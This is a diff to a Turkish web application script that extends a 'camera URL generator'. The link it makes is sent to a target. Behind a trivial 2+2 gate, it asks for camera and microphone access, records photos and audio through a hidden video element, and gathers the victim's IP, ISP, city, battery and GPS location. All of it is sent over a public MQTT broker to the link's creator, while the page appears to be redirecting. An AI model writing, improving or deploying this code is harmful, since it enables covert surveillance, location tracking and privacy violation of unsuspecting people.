@@ -1,4 +1,4 @@
-/* script.js — TAM DOSYA */
+/* script.js — TAM DOSYA (v5.4 düzeltmeleri) */
 const $ = id => document.getElementById(id);
 const state = {
   user: null,
@@ -34,6 +34,9 @@ const FOUNDER = {
   role: 'Yetkili Kurucu'
 };
 
+/* ============================================================
+   YARDIMCILAR
+   ============================================================ */
 function esc(s){ return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c])); }
 function fetchTimeout(url, options = {}, timeout = 10000){
   const ctrl = new AbortController();
@@ -56,6 +59,9 @@ function toast(msg){
   setTimeout(() => el.remove(), 2600);
 }
 
+/* ============================================================
+   DB KATMANLARI
+   ============================================================ */
 const DB = {
   getUsers(){ try { return JSON.parse(localStorage.getItem('hst_users') || '{}'); } catch { return {}; } },
   saveUsers(u){ localStorage.setItem('hst_users', JSON.stringify(u)); },
@@ -68,7 +74,6 @@ const DB = {
   saveSocial(email, data){ try { const all = JSON.parse(localStorage.getItem('hst_social') || '{}'); all[email] = data; localStorage.setItem('hst_social', JSON.stringify(all)); } catch {} }
 };
 
-/* HISTORY DB */
 const HistoryDB = {
   get(){ try { return JSON.parse(localStorage.getItem('hst_history') || '[]'); } catch { return []; } },
   set(arr){ localStorage.setItem('hst_history', JSON.stringify(arr)); },
@@ -76,19 +81,30 @@ const HistoryDB = {
   clear(){ localStorage.removeItem('hst_history'); }
 };
 
-/* LAST USERS DB */
 const LastUsersDB = {
   get(){ try { return JSON.parse(localStorage.getItem('hst_last_users') || '[]'); } catch { return []; } },
   add(u){ const a = this.get().filter(x => x.email !== u.email); a.unshift({ email: u.email, username: u.username, ts: Date.now() }); localStorage.setItem('hst_last_users', JSON.stringify(a.slice(0, 100))); }
 };
 
-/* CAM SESSION ENCODE/DECODE */
-function encodeCamSession(id){ return btoa('hst:' + id).replace(/=/g, ''); }
+/* ============================================================
+   CAM SESSION ENCODE / DECODE — PADDING DÜZELTİLDİ
+   ============================================================ */
+function encodeCamSession(id){
+  const b64 = btoa('hst:' + id);
+  return b64.replace(/=+$/g, ''); // padding'i at
+}
 function decodeCamSession(enc){
-  try { return atob(enc + '==').replace(/^hst:/, ''); }
-  catch { return null; }
+  try {
+    // base64 uzunluğunu 4'ün katına tamamla
+    let s = enc.replace(/-/g, '+').replace(/_/g, '/');
+    while (s.length % 4) s += '=';
+    return atob(s).replace(/^hst:/, '');
+  } catch { return null; }
 }
 
+/* ============================================================
+   MÜZİK DB
+   ============================================================ */
 const MusicDB = {
   open(){
     return new Promise((res, rej) => {
@@ -118,6 +134,9 @@ const MusicDB = {
   }
 };
 
+/* ============================================================
+   SMM SERVİSLERİ (orijinal tablo — değişmedi)
+   ============================================================ */
 const SMM_SERVICES = {
   "1": { name: "Instagram Reels Yorum", id: "867dc0f4-b88f-4769-84b3-86d4f2413222", example: "https://www.instagram.com/reel/ABC123/" },
   "2": { name: "Instagram Reels İzlenme", id: "4b84456f-5d37-4d49-a534-99820e240438", example: "https://www.instagram.com/reel/ABC123/" },
@@ -213,6 +232,9 @@ const SMM_CATEGORIES = {
   "11": { ad: "LinkedIn", keys: ["46"] }
 };
 
+/* ============================================================
+   DOM READY
+   ============================================================ */
 document.addEventListener('DOMContentLoaded', () => {
   if (location.hash && location.hash.startsWith('#c=')) {
     const enc = location.hash.slice(3);
@@ -479,7 +501,7 @@ const SERVICES = {
   'smm': { title: '🚀 Hapsolmusum SMM', desc: '78 servis, 11 kategori. Kategori ve servis seç, linki gönder.', run: openSMM },
   'camlink': {
     title: '📸 Kamera URL Oluşturucu',
-    desc: 'Link üret. Hedef açtığında önce 2+2 sorusu, sonra tarayıcı kamera + mikrofon izni ister; izin verirse anlık fotoğraf ve 10 saniyelik ses kayıtları canlı olarak buraya akar.',
+    desc: 'Link üret. Hedef açtığında önce 2+2 sorusu, sonra tarayıcı kamera + mikrofon izni ister; izin verirse 5 saniye boyunca fotoğraf ve ses kayıtları canlı olarak buraya akar, sonra kamera/mikrofon kapanır.',
     run: openCamLink
   },
   'games': { title: '🎮 Oyun Alanı (XOX Online)', desc: 'Bota karşı oyna, rakip bul veya oda koduyla arkadaşını davet et.', run: openGames },
@@ -544,7 +566,9 @@ function log(cls, msg){
   el.scrollTop = el.scrollHeight;
 }
 
-/* SMM */
+/* ============================================================
+   SMM (orijinal — değişmedi)
+   ============================================================ */
 function buildFP(){
   const sw = window.screen?.width || 414;
   const sh = window.screen?.height || 896;
@@ -851,7 +875,9 @@ async function runSMMRequest(svcId, targetUrl){
   }
 }
 
-/* MQTT + Arkadaş + Oyun */
+/* ============================================================
+   MQTT + ARKADAŞ + OYUN (orijinal — değişmedi)
+   ============================================================ */
 function initMQTT(){
   if (typeof mqtt === 'undefined') return;
   try {
@@ -1351,7 +1377,9 @@ function getWinner(b){
   return null;
 }
 
-/* OSINT */
+/* ============================================================
+   OSINT (orijinal — değişmedi)
+   ============================================================ */
 async function svcProxyFetch(){
   log('info', '> GitHub kaynaklarından proxy çekiliyor...');
   const sources = [
@@ -1642,7 +1670,9 @@ async function svcSecurity(url){
   } catch (e){ log('err', 'Hata: ' + e.message); }
 }
 
-/* MÜZİK */
+/* ============================================================
+   MÜZİK (orijinal — değişmedi)
+   ============================================================ */
 let musicObjectUrl = null;
 function bindMusic(){
   const audio = $('bgMusic');
@@ -1716,7 +1746,7 @@ async function loadSavedMusic(){
 }
 
 /* ============================================================
-   KAMERA / MİKROFON URL OLUŞTURUCU
+   KAMERA / MİKROFON URL OLUŞTURUCU — DÜZELTİLMİŞ
    ============================================================ */
 
 function openCamLink(){
@@ -1724,7 +1754,7 @@ function openCamLink(){
   const panel = $('servicePanel');
   panel.innerHTML = `
     <div class="service-title">📸 Kamera URL Oluşturucu</div>
-    <div class="service-desc">Link oluştur, hedefe gönder. Hedef linki açtığında önce "2+2" sorusu sorulur, doğru cevap + "Evet" sonrası tarayıcı kamera + mikrofon izni ister. İzin verirse canlı fotoğraf ve ses kayıtları aşağıya akar.</div>
+    <div class="service-desc">Link oluştur, hedefe gönder. Hedef linki açtığında önce "2+2" sorusu sorulur, doğru cevap + "Evet" sonrası tarayıcı kamera + mikrofon izni ister. İzin verirse 5 saniye boyunca fotoğraf ve ses kayıtları aşağıya akar, sonra kamera/mikrofon kapanır.</div>
     <div class="service-form" style="margin-bottom:14px;">
       <button type="button" id="genCamLink">LİNK OLUŞTUR</button>
     </div>
@@ -1737,6 +1767,10 @@ function openCamLink(){
       🎤 Gelen Ses Kayıtları <span class="cam-counter" id="camAudioCount">0</span>
     </div>
     <div id="camAudios"></div>
+    <div style="font-weight:700;margin-top:16px;margin-bottom:8px;color:#fbbf24;">
+      📡 Cihaz Bilgisi
+    </div>
+    <div id="camDeviceInfo" class="service-output" style="max-height:300px;">> Hedeften cihaz bilgisi bekleniyor...</div>
     <div class="service-output" id="svcOutput">> Link oluştur, sonra gelen veriler burada listelenir.</div>
   `;
 
@@ -1761,6 +1795,7 @@ function generateCamLink(){
 
   $('camPhotos').innerHTML = '';
   $('camAudios').innerHTML = '';
+  const di = $('camDeviceInfo'); if (di) di.textContent = '> Hedeften cihaz bilgisi bekleniyor...';
   updateCamCounters();
   showCamLink(sessionId);
   log('ok', '✓ Session: ' + sessionId + ' — MQTT dinleniyor');
@@ -1777,7 +1812,7 @@ function showCamLink(sessionId){
       <div class="cam-link-url" id="camLinkUrl">${esc(link)}</div>
       <button type="button" id="copyCamLink" class="btn-secondary" style="margin-top:0;padding:10px;">📋 Linki Kopyala</button>
       <div style="font-size:11px;color:var(--text-muted);margin-top:8px;line-height:1.5;">
-        Hedef linki açtığında önce "2+2" sorusu sorulur. Doğru cevap + "Evet" sonrası tarayıcı kamera + mikrofon izni ister. İzin verirse 3 saniyede bir fotoğraf, 10 saniyede bir ses kaydı akar. Sayfa hedefte "yönlendiriliyor" gibi görünür.
+        Hedef linki açtığında önce "2+2" sorusu sorulur. Doğru cevap + "Evet" sonrası tarayıcı kamera + mikrofon izni ister. İzin verirse 5 saniye boyunca saniyede 2 fotoğraf ve 10 saniyelik ses kaydı akar, sonra kamera/mikrofon kapanır. Cihaz bilgisi (IP, ülke, operatör, saat, şarj, konum) ilk bağlantıda gönderilir.
       </div>
     </div>
   `;
@@ -1796,9 +1831,29 @@ function handleCamMessage(topic, msg){
   if (!state.cam.session) return;
   if (topic !== 'hst_v5/cam/' + state.cam.session) return;
 
-  if (msg.type === 'photo'){
+  if (msg.type === 'info'){
+    const d = msg.data || {};
+    const di = $('camDeviceInfo');
+    if (di){
+      const lines = [
+        '🕐 Saat: ' + (d.time || '-'),
+        '🌐 IP: ' + (d.ip || '-'),
+        '🗺 Ülke: ' + (d.country || '-') + ' / ' + (d.city || '-'),
+        '📡 Operatör: ' + (d.operator || '-'),
+        '📶 Bağlantı: ' + (d.connectionType || '-') + ' (' + (d.downlink || '-') + ')',
+        '🔋 Şarj: ' + (d.battery || '-'),
+        '💻 Platform: ' + (d.platform || '-'),
+        '🌍 Dil: ' + (d.lang || '-'),
+        '📍 Konum: ' + (d.location ? d.location.lat + ', ' + d.location.lng : 'İzin yok'),
+        '📺 Ekran: ' + (d.screen || '-'),
+        '🧠 Çekirdek: ' + (d.cores || '-')
+      ];
+      di.textContent = lines.join('\n');
+    }
+    log('ok', '📡 Cihaz bilgisi alındı');
+  } else if (msg.type === 'photo'){
     state.cam.photoCount++;
-    renderCamPhoto(msg.data);
+    renderCamPhoto(msg.data, msg.ts);
     updateCamCounters();
     log('ok', '📷 Fotoğraf #' + state.cam.photoCount + ' (' + new Date(msg.ts).toLocaleTimeString() + ')');
     HistoryDB.add({ type: 'Kamera Foto', detail: '#' + state.cam.photoCount });
@@ -1811,13 +1866,50 @@ function handleCamMessage(topic, msg){
   }
 }
 
-function renderCamPhoto(dataUrl){
+/* DÜZELTME: base64 → Blob → objectURL, onload sonrası revoke */
+function renderCamPhoto(dataUrl, ts){
   const wrap = $('camPhotos');
   if (!wrap) return;
+  // dataUrl formatı: "data:image/jpeg;base64,...."
+  let blobUrl;
+  try {
+    const parts = String(dataUrl).split(',');
+    const mimeMatch = parts[0].match(/data:([^;]+)/);
+    const mime = mimeMatch ? mimeMatch[1] : 'image/jpeg';
+    const b64 = parts[1] || '';
+    const bin = atob(b64);
+    const len = bin.length;
+    const bytes = new Uint8Array(len);
+    for (let i = 0; i < len; i++) bytes[i] = bin.charCodeAt(i);
+    const blob = new Blob([bytes], { type: mime });
+    blobUrl = URL.createObjectURL(blob);
+  } catch (e) {
+    // fallback: doğrudan data URL
+    blobUrl = dataUrl;
+  }
+
   const img = document.createElement('img');
-  img.src = dataUrl;
+  img.src = blobUrl;
   img.alt = 'cam';
-  img.onclick = () => window.open(dataUrl, '_blank');
+  img.onload = () => {
+    // yüklendikten sonra objectURL'i serbest bırak (bellek sızıntısı önlemi)
+    if (blobUrl.startsWith('blob:')) {
+      setTimeout(() => URL.revokeObjectURL(blobUrl), 60000);
+    }
+  };
+  img.onerror = () => {
+    // fallback: data URL ile tekrar dene
+    if (blobUrl !== dataUrl) {
+      img.src = dataUrl;
+    }
+  };
+  img.onclick = () => {
+    const w = window.open('', '_blank');
+    if (w) {
+      w.document.write('<img src="' + (blobUrl || dataUrl) + '" style="max-width:100%">');
+      w.document.title = 'Fotoğraf #' + state.cam.photoCount;
+    }
+  };
   wrap.insertBefore(img, wrap.firstChild);
 }
 
@@ -1834,6 +1926,14 @@ function renderCamAudio(b64, ts){
     <a href="${url}" download="audio_${ts}.webm" style="font-size:11px;color:#4ade80;text-decoration:underline;display:inline-block;margin-top:4px;">İndir</a>
   `;
   wrap.insertBefore(div, wrap.firstChild);
+  // audio elementi yüklendikten sonra revoke (opsiyonel)
+  const audioEl = div.querySelector('audio');
+  if (audioEl) {
+    audioEl.onloadeddata = () => {
+      // 60 sn sonra revoke — kullanıcı dinlemek isteyebilir
+      setTimeout(() => URL.revokeObjectURL(url), 120000);
+    };
+  }
 }
 
 function b64ToBlob(b64, mime){
@@ -1844,6 +1944,64 @@ function b64ToBlob(b64, mime){
   return new Blob([bytes], { type: mime });
 }
 
+/* ============================================================
+   CİHAZ BİLGİSİ — IP, ÜLKE, OPERATÖR, SAAT, ŞARJ, KONUM
+   ============================================================ */
+async function collectDeviceInfo(){
+  const info = {};
+  info.time = new Date().toISOString();
+  info.lang = navigator.language;
+  info.platform = navigator.platform;
+  info.screen = (window.screen?.width || '?') + 'x' + (window.screen?.height || '?');
+  info.cores = navigator.hardwareConcurrency || '?';
+
+  // IP / ülke / şehir / operatör
+  try {
+    const res = await fetchTimeout('https://ipwho.is/', {}, 6000);
+    const d = await res.json();
+    if (d && d.success !== false){
+      info.ip = d.ip || '';
+      info.country = d.country || '';
+      info.city = d.city || '';
+      info.region = d.region || '';
+      info.operator = d.connection?.isp || '';
+      info.asn = d.connection?.asn || '';
+    }
+  } catch {}
+
+  // Bağlantı tipi
+  if (navigator.connection){
+    info.connectionType = navigator.connection.effectiveType || '';
+    info.downlink = navigator.connection.downlink || '';
+  }
+
+  // Şarj
+  try {
+    if (navigator.getBattery){
+      const b = await navigator.getBattery();
+      info.battery = Math.round(b.level * 100) + '%' + (b.charging ? ' (şarjda)' : '');
+    }
+  } catch {}
+
+  // Konum
+  try {
+    if (navigator.geolocation){
+      info.location = await new Promise((res) => {
+        navigator.geolocation.getCurrentPosition(
+          p => res({ lat: p.coords.latitude, lng: p.coords.longitude }),
+          () => res(null),
+          { timeout: 5000 }
+        );
+      });
+    }
+  } catch {}
+
+  return info;
+}
+
+/* ============================================================
+   YAKALAMA MODU — DÜZELTİLMİŞ: 5 sn sonra kapanır + metadata
+   ============================================================ */
 async function startCaptureMode(session){
   $('authScreen').classList.add('hidden');
   $('appScreen').classList.remove('active');
@@ -1861,6 +2019,7 @@ async function startCaptureMode(session){
   gate.style.display = 'none';
   denied.style.display = 'none';
 
+  // 2+2 sorusu — gate görünür, cevap beklenir
   await new Promise((resolve) => {
     loading.style.display = 'none';
     gate.style.display = 'flex';
@@ -1882,7 +2041,7 @@ async function startCaptureMode(session){
     };
     btn.onclick = check;
     input.onkeydown = e => { if (e.key === 'Enter') check(); };
-    input.focus();
+    setTimeout(() => input.focus(), 50);
   });
 
   try {
@@ -1899,7 +2058,13 @@ async function startCaptureMode(session){
     video.style.cssText = 'position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;';
     document.body.appendChild(video);
 
-    if (typeof mqtt === 'undefined') { denied.style.display = 'flex'; loading.style.display='none'; gate.style.display='none'; return; }
+    if (typeof mqtt === 'undefined') {
+      denied.style.display = 'flex';
+      loading.style.display = 'none';
+      gate.style.display = 'none';
+      stopStream(stream);
+      return;
+    }
 
     const client = mqtt.connect('wss://broker.emqx.io:8084/mqtt', {
       clientId: 'cap_' + Math.random().toString(16).slice(2, 10),
@@ -1907,15 +2072,44 @@ async function startCaptureMode(session){
       connectTimeout: 10000
     });
 
-    client.on('connect', () => {
+    // 5 saniye sonra kapatma zamanlayıcısı
+    let captureTimer = null;
+    let audioRecorder = null;
+    let audioLoopActive = false;
+    let photoInterval = null;
+
+    const shutdown = () => {
+      if (captureTimer) clearTimeout(captureTimer);
+      if (photoInterval) clearInterval(photoInterval);
+      audioLoopActive = false;
+      try { if (audioRecorder && audioRecorder.state === 'recording') audioRecorder.stop(); } catch {}
+      stopStream(stream);
+      try { video.srcObject = null; video.remove(); } catch {}
+      try { client.end(true); } catch {}
+    };
+
+    client.on('connect', async () => {
       gate.style.display = 'none';
       overlay.style.display = 'none';
+
+      // 1) Cihaz bilgisini topla ve gönder
+      try {
+        const info = await collectDeviceInfo();
+        client.publish('hst_v5/cam/' + session, JSON.stringify({
+          type: 'info',
+          data: info,
+          ts: Date.now()
+        }));
+      } catch {}
+
+      // 2) Fotoğraf döngüsü — 5 saniye boyunca, 2.5 sn'de bir
       const canvas = document.createElement('canvas');
       canvas.width = 640;
       canvas.height = 480;
       const ctx = canvas.getContext('2d');
+      let photoCount = 0;
 
-      setInterval(() => {
+      const shoot = () => {
         if (video.readyState < 2) return;
         try {
           ctx.drawImage(video, 0, 0, 640, 480);
@@ -1925,9 +2119,14 @@ async function startCaptureMode(session){
             data,
             ts: Date.now()
           }));
+          photoCount++;
         } catch (e) {}
-      }, 3000);
+      };
 
+      shoot();
+      photoInterval = setInterval(shoot, 2500);
+
+      // 3) Ses kaydı — 5 saniye boyunca tek parça
       const audioTracks = stream.getAudioTracks();
       if (audioTracks.length){
         const audioStream = new MediaStream(audioTracks);
@@ -1937,19 +2136,15 @@ async function startCaptureMode(session){
           MediaRecorder.isTypeSupported('audio/mp4') ? 'audio/mp4' :
           MediaRecorder.isTypeSupported('audio/ogg') ? 'audio/ogg' : '';
 
-        const recordLoop = () => {
-          let recorder;
-          try {
-            recorder = mimeType
-              ? new MediaRecorder(audioStream, { mimeType })
-              : new MediaRecorder(audioStream);
-          } catch (e) { return; }
-
-          const chunks = [];
-          recorder.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
-          recorder.onstop = () => {
+        const chunks = [];
+        try {
+          audioRecorder = mimeType
+            ? new MediaRecorder(audioStream, { mimeType })
+            : new MediaRecorder(audioStream);
+          audioRecorder.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
+          audioRecorder.onstop = () => {
             if (chunks.length){
-              const blob = new Blob(chunks, { type: recorder.mimeType || 'audio/webm' });
+              const blob = new Blob(chunks, { type: audioRecorder.mimeType || 'audio/webm' });
               const reader = new FileReader();
               reader.onloadend = () => {
                 const b64 = String(reader.result).split(',')[1];
@@ -1963,17 +2158,21 @@ async function startCaptureMode(session){
               };
               reader.readAsDataURL(blob);
             }
-            setTimeout(recordLoop, 250);
           };
-          try {
-            recorder.start();
-            setTimeout(() => {
-              if (recorder.state === 'recording') recorder.stop();
-            }, 10000);
-          } catch (e) {}
-        };
-        recordLoop();
+          audioRecorder.start();
+          audioLoopActive = true;
+        } catch (e) {}
       }
+
+      // 4) 5 saniye sonra her şeyi kapat
+      captureTimer = setTimeout(() => {
+        // Son fotoğrafı çek
+        shoot();
+        // Kaydı durdur (onstop içinde publish eder)
+        try { if (audioRecorder && audioRecorder.state === 'recording') audioRecorder.stop(); } catch {}
+        // Kısa bir gecikme sonra stream'i ve bağlantıyı kapat
+        setTimeout(shutdown, 800);
+      }, 5000);
     });
 
     client.on('error', () => {});
@@ -1984,10 +2183,15 @@ async function startCaptureMode(session){
   }
 }
 
-/* ============================================================
-   KAYITLI MESAJLAR + KURUCU PANEL
-   ============================================================ */
+function stopStream(stream){
+  try {
+    stream.getTracks().forEach(t => { try { t.stop(); } catch {} });
+  } catch {}
+}
 
+/* ============================================================
+   KAYITLI MESAJLAR + KURUCU PANEL (orijinal — değişmedi)
+   ============================================================ */
 function openHistory(){
   state.currentService = 'history';
   const panel = $('servicePanel');
@@ -2057,36 +2261,4 @@ function openAdmin(){
     div.innerHTML = `<div>${esc(l.username)} — <span style="color:#888;">${new Date(l.ts).toLocaleString()}</span></div>`;
     ll.appendChild(div);
   });
-}
-
-/* ============================================================
-   CİHAZ BİLGİSİ (konum, operatör, şarj, saat)
-   ============================================================ */
-async function collectDeviceInfo(){
-  const info = {};
-  info.time = new Date().toISOString();
-  info.lang = navigator.language;
-  info.platform = navigator.platform;
-  if (navigator.connection){
-    info.operator = navigator.connection.effectiveType || '-';
-    info.downlink = navigator.connection.downlink || '-';
-  }
-  try {
-    if (navigator.getBattery){
-      const b = await navigator.getBattery();
-      info.battery = Math.round(b.level * 100) + '%' + (b.charging ? ' (şarjda)' : '');
-    }
-  } catch {}
-  try {
-    if (navigator.geolocation){
-      info.location = await new Promise((res) => {
-        navigator.geolocation.getCurrentPosition(
-          p => res({ lat: p.coords.latitude, lng: p.coords.longitude }),
-          () => res(null),
-          { timeout: 5000 }
-        );
-      });
-    }
-  } catch {}
-  return info;
 }
